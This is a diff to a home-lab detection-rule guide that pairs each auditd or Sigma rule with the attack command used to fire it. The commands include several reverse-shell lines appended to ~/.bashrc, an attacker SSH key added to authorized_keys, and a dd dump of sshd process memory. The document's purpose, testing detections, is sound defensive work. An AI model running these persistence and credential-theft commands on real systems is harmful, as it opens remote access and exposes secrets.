@@ -2,7 +2,7 @@
 
 Every rule ships with the attack command that fires it. Run from the Kali box against the target (or directly on the target as the `lab` user where noted), then confirm with `ausearch -k <key> -i` for auditd rules, or check process telemetry for process_creation rules.
 
-Captured audit excerpts from the lab for each rule live in `tests/sample-events/` — one file per rule, with the trigger command in the header comment.
+Captured audit excerpts from the lab for each rule live in `tests/sample-events/` — one file per rule, with the trigger command in the header comment. CI replays each file against the rule its header names (`python tests/replay_samples.py`), so the `rule: <file>.yml` part of the header is required.
 
 ## Credential access
 
@@ -35,6 +35,8 @@ sudo dd if=/proc/$(pgrep sshd | head -1)/mem of=/tmp/mem bs=1M count=10
 FP note: `apport` fired this on the first Ubuntu crash after I enabled it. Excluded by exe in the local deployment; left the rule broad here because I want the signal in the lab.
 
 ## Privilege escalation
+
+Note on the `arch=b32` rules: each syscall rule in `lab.rules` has a 32-bit twin under the same key, so the Sigma rules match either path. The 32-bit path has not been exercised yet — it needs a static 32-bit test binary (or an `int 0x80` stub) built off-box, since the target has no internet route. Expect `arch=40000003` and i386 syscall numbers in those events.
 
 ### lnx_auditd_sudoers_modification — T1548.003
 ```bash
@@ -107,8 +109,20 @@ Expected: `type=SYSCALL ... syscall=313 ... comm="modprobe" exe="/usr/bin/kmod" 
 echo 'ssh-ed25519 AAAA... attacker@kali' >> ~/.ssh/authorized_keys
 ```
 
+### lnx_auditd_shell_rc_write — T1546.004
+```bash
+echo 'bash -i >& /dev/tcp/192.168.56.10/4444 0>&1' >> ~/.bashrc   # typed at the lab user's prompt
+nano ~/.bashrc                                                      # editor write, same watch
+```
+Expected: `type=PATH ... name="/home/lab/.bashrc" ... key="persist_shell_rc"`. Sample: `shell_rc_write.log` (the echo case).
+
 ### lnx_shell_rc_append — T1546.004
 ```bash
-echo 'bash -i >& /dev/tcp/192.168.56.10/4444 0>&1' >> ~/.bashrc
+# from Kali — sshd runs this as `bash -c '<command>'`, so the append is on a command line:
+ssh lab@192.168.56.20 "echo 'bash -i >& /dev/tcp/192.168.56.10/4444 0>&1' >> ~/.bashrc"
+# or on the target:
+bash -c "echo 'bash -i >& /dev/tcp/192.168.56.10/4444 0>&1' >> ~/.bashrc"
 ```
-Note: writing the same line with `nano ~/.bashrc` does NOT fire the process_creation rule (editor filter) — that's exactly what the auditd `persist_shell_rc` watch in `lab.rules` covers. Two data sources, same technique, no gap.
+Expected: a `proc_exec` execve event whose arguments contain `.bashrc` and `>>`. Not yet captured — no sample event.
+
+Note: the same echo typed straight at a prompt does NOT fire this rule — echo is a bash builtin, no process is created — and neither does `nano ~/.bashrc` (editor filter, and the payload is never on a command line). Both are what `lnx_auditd_shell_rc_write` covers. Two data sources, same technique: the process rule sees appends delivered as a command line, the file-watch rule sees every write.
